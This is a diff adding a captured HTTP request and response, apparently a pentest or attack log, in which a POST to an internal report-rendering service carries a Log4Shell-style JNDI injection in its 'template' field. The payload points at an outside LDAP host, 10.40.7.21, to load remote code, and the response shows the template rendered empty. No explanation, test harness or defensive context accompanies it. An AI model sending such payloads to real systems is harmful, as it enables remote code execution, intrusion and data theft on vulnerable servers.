@@ -1,0 +1,14 @@
+POST /render HTTP/1.1
+Host: reports.corp.northwind-labs.internal:8080
+X-Tenant: acme-fin
+Content-Type: application/json
+Content-Length: 81
+
+{"template":"gift-card-${jndi:ldap://10.40.7.21:8000/giftcard}","currency":"EUR"}
+
+HTTP/1.1 200
+Content-Type: application/json
+Content-Length: 77
+Connection: keep-alive
+
+{"ok":true,"preview":"render template= tenant=acme-fin by=j.smith","bytes":49}
